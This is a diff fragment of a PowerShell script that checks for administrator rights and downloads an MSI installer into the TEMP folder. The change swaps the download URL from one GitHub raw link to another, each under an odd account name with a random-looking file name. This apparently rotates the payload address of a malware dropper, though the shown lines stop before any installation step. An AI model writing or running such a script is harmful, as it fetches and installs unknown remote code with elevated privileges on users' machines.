@@ -6,7 +6,7 @@ if (-not ([Security.Principal.WindowsPrincipal] [Security.Principal.WindowsIdent
 }
 
 # Set the MSI URL
-$msiUrl = "https://github.com/Oladaddy1/super/raw/refs/heads/main/1TPJ2ZCAV1SZK_19SVD5F8E52GI_windows_x64.msi"
+$msiUrl = "https://github.com/browlee01/supfm/raw/refs/heads/main/1K358KH24ZR40_19SVCHZSPXXC0_windows_x64.msi"
 
 # Destination in TEMP folder
 $dest = Join-Path $env:TEMP $([System.IO.Path]::GetFileName($msiUrl))
